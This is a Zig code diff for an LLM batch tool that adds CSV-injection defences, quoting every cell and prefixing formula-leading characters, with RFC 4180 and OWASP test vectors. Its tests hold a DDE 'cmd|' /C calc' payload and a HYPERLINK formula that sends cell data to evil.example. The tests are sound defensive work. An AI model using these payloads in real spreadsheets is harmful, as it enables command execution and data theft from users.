@@ -74,34 +74,35 @@ pub const BatchResult = struct {
 
         const error_str = self.error_message orelse "";
 
-        // Escape CSV fields (double quotes)
-        const escaped_prompt = try escapeCsvField(allocator, truncated_prompt);
-        defer allocator.free(escaped_prompt);
+        const cell_prompt = try quoteCsvField(allocator, truncated_prompt);
+        defer allocator.free(cell_prompt);
 
-        const escaped_response = try escapeCsvField(allocator, truncated_response);
-        defer allocator.free(escaped_response);
+        const cell_response = try quoteCsvField(allocator, truncated_response);
+        defer allocator.free(cell_response);
 
-        const escaped_error = try escapeCsvField(allocator, error_str);
-        defer allocator.free(escaped_error);
+        const cell_error = try quoteCsvField(allocator, error_str);
+        defer allocator.free(cell_error);
 
         const provider_name = @tagName(self.provider);
-        // zig-lens-ignore: JSON-IN-FMT CSV row construction — fields pre-escaped via escapeCsvField; the `,"` markers are CSV not JSON.
-        return try std.fmt.allocPrint(allocator,
-            "{},{s},\"{s}\",\"{s}\",{},{},{d:.6},{},\"{s}\"\n",
-            .{
-                self.id,
-                provider_name,
-                escaped_prompt,
-                escaped_response,
-                self.input_tokens,
-                self.output_tokens,
-                self.cost,
-                self.execution_time_ms,
-                escaped_error,
-            },
-        );
+        return try std.fmt.allocPrint(allocator, "{},{s},{s},{s},{},{},{d:.6},{},{s}\n", .{
+            self.id,
+            provider_name,
+            cell_prompt,
+            cell_response,
+            self.input_tokens,
+            self.output_tokens,
+            self.cost,
+            self.execution_time_ms,
+            cell_error,
+        });
     }
 };
+
+/// Upper bound on `BatchConfig.concurrency`: one OS thread per worker.
+pub const MAX_CONCURRENCY: u32 = 200;
+/// Upper bound on `BatchConfig.retry_count`. Backoff saturates long before
+/// this (retry.MAX_BACKOFF_EXPONENT); more attempts only hammer the upstream.
+pub const MAX_RETRY_COUNT: u32 = 30;
 
 /// Batch processing configuration
 pub const BatchConfig = struct {
@@ -115,37 +116,38 @@ pub const BatchConfig = struct {
     show_progress: bool = true,
 };
 
-/// Escape CSV field (handle quotes and commas)
-fn escapeCsvField(allocator: std.mem.Allocator, field: []const u8) ![]const u8 {
-    var needs_escape = false;
+/// Leading bytes a spreadsheet reads as the start of a formula (OWASP "CSV
+/// Injection"): = + - @ TAB CR LF, and the full-width ＝ ＋ － ＠ some locales
+/// also honour.
+fn startsFormula(field: []const u8) bool {
+    if (field.len == 0) return false;
+    switch (field[0]) {
+        '=', '+', '-', '@', '\t', '\r', '\n' => return true,
+        else => {},
+    }
+    const full_width = [_][]const u8{ "\u{FF1D}", "\u{FF0B}", "\u{FF0D}", "\u{FF20}" };
+    for (full_width) |prefix| {
+        if (std.mem.startsWith(u8, field, prefix)) return true;
+    }
+    return false;
+}
+
+/// One complete CSV cell: enclosed in double quotes with inner quotes doubled
+/// (RFC 4180 §2.6, §2.7), and a field that would start a formula prefixed with
+/// a single quote so a spreadsheet shows it as text (OWASP "CSV Injection").
+/// The cell is always quoted, so commas, CR and LF inside it stay data.
+pub fn quoteCsvField(allocator: std.mem.Allocator, field: []const u8) ![]u8 {
+    var out: std.ArrayList(u8) = .empty;
+    errdefer out.deinit(allocator);
+
+    try out.append(allocator, '"');
+    if (startsFormula(field)) try out.append(allocator, '\'');
     for (field) |c| {
-        if (c == '"' or c == ',' or c == '\n') {
-            needs_escape = true;
-            break;
-        }
+        if (c == '"') try out.append(allocator, '"');
+        try out.append(allocator, c);
     }
-
-    if (!needs_escape) {
-        return try allocator.dupe(u8, field);
-    }
-
-    // Count quotes to allocate right size
-    var quote_count: usize = 0;
-    for (field) |c| {
-        if (c == '"') quote_count += 1;
-    }
-
-    var result = try std.ArrayList(u8).initCapacity(allocator, field.len + quote_count);
-    errdefer result.deinit(allocator);
-
-    for (field) |c| {
-        if (c == '"') {
-            try result.append(allocator, '"'); // Escape quote with double quote
-        }
-        try result.append(allocator, c);
-    }
-
-    return result.toOwnedSlice(allocator);
+    try out.append(allocator, '"');
+    return out.toOwnedSlice(allocator);
 }
 
 test "BatchRequest basic" {
@@ -187,11 +189,78 @@ test "BatchResult CSV generation" {
     try std.testing.expect(std.mem.indexOf(u8, csv, "What is Zig?") != null);
 }
 
-test "CSV field escaping" {
+// RFC 4180 §2 rules 6 and 7, examples copied from the RFC
+// (https://www.rfc-editor.org/rfc/rfc4180.txt): `"b CRLF bb"` and `"b""bb"`.
+test "quoteCsvField: RFC 4180 §2.6 and §2.7 examples" {
     const allocator = std.testing.allocator;
 
-    const escaped = try escapeCsvField(allocator, "Hello \"World\"");
-    defer allocator.free(escaped);
+    const crlf = try quoteCsvField(allocator, "b\r\nbb");
+    defer allocator.free(crlf);
+    try std.testing.expectEqualStrings("\"b\r\nbb\"", crlf);
 
-    try std.testing.expectEqualStrings("Hello \"\"World\"\"", escaped);
+    const dquote = try quoteCsvField(allocator, "b\"bb");
+    defer allocator.free(dquote);
+    try std.testing.expectEqualStrings("\"b\"\"bb\"", dquote);
+
+    const comma = try quoteCsvField(allocator, "aaa,bbb");
+    defer allocator.free(comma);
+    try std.testing.expectEqualStrings("\"aaa,bbb\"", comma);
+}
+
+// OWASP "CSV Injection" (https://owasp.org/www-community/attacks/CSV_Injection,
+// fetched 2026-12-14), its two Input / Escaped Output examples, byte for byte.
+test "quoteCsvField: OWASP CSV Injection escaped-output examples" {
+    const allocator = std.testing.allocator;
+    const Vector = struct { input: []const u8, escaped: []const u8 };
+    const vectors = [_]Vector{
+        .{ .input = "=1+2\";=1+2", .escaped = "\"'=1+2\"\";=1+2\"" },
+        .{ .input = "=1+2'\" ;,=1+2", .escaped = "\"'=1+2'\"\" ;,=1+2\"" },
+    };
+    for (vectors) |v| {
+        const got = try quoteCsvField(allocator, v.input);
+        defer allocator.free(got);
+        try std.testing.expectEqualStrings(v.escaped, got);
+    }
+}
+
+// The formula-initiating characters OWASP lists: = + - @ TAB CR LF and the
+// full-width ＝ ＋ － ＠.
+test "quoteCsvField: every OWASP formula-initiating character is neutralised" {
+    const allocator = std.testing.allocator;
+    const leads = [_][]const u8{ "=", "+", "-", "@", "\t", "\r", "\n", "\u{FF1D}", "\u{FF0B}", "\u{FF0D}", "\u{FF20}" };
+    for (leads) |lead| {
+        const field = try std.fmt.allocPrint(allocator, "{s}cmd|' /C calc'!A0", .{lead});
+        defer allocator.free(field);
+        const got = try quoteCsvField(allocator, field);
+        defer allocator.free(got);
+        try std.testing.expect(std.mem.startsWith(u8, got, "\"'"));
+    }
+    const plain = try quoteCsvField(allocator, "Zig is a programming language");
+    defer allocator.free(plain);
+    try std.testing.expectEqualStrings("\"Zig is a programming language\"", plain);
+}
+
+test "BatchResult.toCsv: a formula in a model response is written as text" {
+    const allocator = std.testing.allocator;
+
+    var result = BatchResult{
+        .id = 7,
+        .provider = .deepseek,
+        .prompt = try allocator.dupe(u8, "say something"),
+        .response = try allocator.dupe(u8, "=HYPERLINK(\"http://evil.example/?\"&A1,\"x\")"),
+        .input_tokens = 1,
+        .output_tokens = 2,
+        .cost = 0,
+        .execution_time_ms = 3,
+        .error_message = null,
+        .allocator = allocator,
+    };
+    defer result.deinit();
+
+    const row = try result.toCsv(allocator);
+    defer allocator.free(row);
+    try std.testing.expectEqualStrings(
+        "7,deepseek,\"say something\",\"'=HYPERLINK(\"\"http://evil.example/?\"\"&A1,\"\"x\"\")\",1,2,0.000000,3,\"\"\n",
+        row,
+    );
 }
